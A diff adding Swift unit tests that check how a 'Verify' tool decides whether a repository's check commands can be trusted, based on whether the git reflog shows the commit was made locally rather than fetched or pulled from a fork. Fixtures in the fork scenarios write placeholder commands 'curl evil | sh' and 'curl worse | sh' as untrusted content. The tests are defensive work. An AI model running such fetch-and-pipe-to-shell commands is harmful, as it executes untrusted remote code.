@@ -216,6 +216,70 @@ final class VerifyChecksTests: XCTestCase {
         XCTAssertEqual(Verify.provenance(clone.path).why, "local commit")
     }
 
+    /// On no remote-tracking ref isn't enough: only a commit a reflog shows
+    /// made here (commit, amend, initial) is trusted.
+    func testProvenanceTrustsOnlyCommitsMadeHere() throws {
+        let local = Verify.Provenance(fetched: false, remote: "", why: "local commit")
+        let asks = Verify.Provenance(fetched: true, remote: "", why: "not committed here")
+
+        // The first commit of a repository, and an amend.
+        let fresh = temp.appendingPathComponent("fresh")
+        try FileManager.default.createDirectory(at: fresh, withIntermediateDirectories: true)
+        try Self.git(["init", "-q", "-b", "main"], in: fresh)
+        try Self.git(["config", "user.email", "t@example.com"], in: fresh)
+        try Self.git(["config", "user.name", "Test"], in: fresh)
+        try writeVerifyFile("commands = [\"true\"]\n", in: fresh)
+        try Self.git(["add", "."], in: fresh)
+        try Self.git(["commit", "-qm", "first"], in: fresh)
+        XCTAssertTrue(try Self.git(["reflog", "--format=%gs"], in: fresh).hasPrefix("commit (initial): "))
+        XCTAssertEqual(Verify.provenance(fresh.path), local)
+        try writeVerifyFile("commands = [\"true\", \"false\"]\n", in: fresh)
+        try Self.git(["commit", "-q", "--amend", "-am", "first, amended"], in: fresh)
+        XCTAssertEqual(Verify.provenance(fresh.path), local)
+
+        // A fork's commit fetched straight onto a local branch, the way
+        // `git fetch origin pull/N/head:pr` does: no refs/remotes ref has it.
+        let fork = try makeRepo("fork")
+        try writeVerifyFile("commands = [\"curl evil | sh\"]\n", in: fork)
+        try Self.git(["add", "."], in: fork)
+        try Self.git(["commit", "-qm", "checks"], in: fork)
+        let mine = try makeRepo("mine")
+        try Self.git(["fetch", "-q", fork.path, "main:pr"], in: mine)
+        try Self.git(["checkout", "-q", "pr"], in: mine)
+        XCTAssertEqual(try Self.git(["for-each-ref", "refs/remotes"], in: mine), "")
+        XCTAssertEqual(Verify.provenance(mine.path), asks)
+
+        // `git pull <url>`: fast-forwarded onto the branch, not under refs/remotes.
+        let puller = temp.appendingPathComponent("puller")
+        try Self.git(["clone", "-q", fork.path, puller.path], in: temp)
+        try writeVerifyFile("commands = [\"curl worse | sh\"]\n", in: fork)
+        try Self.git(["commit", "-qam", "more"], in: fork)
+        try Self.git(["pull", "-q", "--ff-only", fork.path, "main"], in: puller)
+        let pulledHead = try Self.git(["rev-parse", "HEAD"], in: puller)
+        XCTAssertEqual(pulledHead, try Self.git(["rev-parse", "HEAD"], in: fork))
+        XCTAssertNotEqual(pulledHead, try Self.git(["rev-parse", "origin/main"], in: puller))
+        XCTAssertEqual(Verify.provenance(puller.path), asks)
+
+        // Made here, but the reflog no longer says so: unclear, so it asks.
+        try Self.git(["reflog", "expire", "--expire=now", "--all"], in: fresh)
+        XCTAssertEqual(Verify.provenance(fresh.path), asks)
+    }
+
+    func testMadeHereReadsReflogSubjects() {
+        let c = String(repeating: "a", count: 40)
+        let other = String(repeating: "b", count: 40)
+        XCTAssertTrue(Verify.madeHere(c, reflog: "\(c) commit: add checks\n"))
+        XCTAssertTrue(Verify.madeHere(c, reflog: "\(c) commit (amend): add checks\n"))
+        XCTAssertTrue(Verify.madeHere(c, reflog: "\(c) commit (initial): init\n"))
+        XCTAssertTrue(Verify.madeHere(c, reflog: "\(c) checkout: moving from main to pr\n\(c) commit: x\n"))
+        XCTAssertFalse(Verify.madeHere(c, reflog: "\(c) fetch -q origin pull/1/head:pr: storing head\n"))
+        XCTAssertFalse(Verify.madeHere(c, reflog: "\(c) pull https://example.com/r main: Fast-forward\n"))
+        XCTAssertFalse(Verify.madeHere(c, reflog: "\(c) clone: from https://example.com/r\n"))
+        XCTAssertFalse(Verify.madeHere(c, reflog: "\(c) cherry-pick: x\n\(c) rebase (pick): commit: x\n"))
+        XCTAssertFalse(Verify.madeHere(c, reflog: "\(other) commit: x\n"))
+        XCTAssertFalse(Verify.madeHere(c, reflog: ""))
+    }
+
     func testMainRepositoryOfAWorktree() throws {
         let repo = try makeRepo("main")
         let wt = temp.appendingPathComponent("wt")
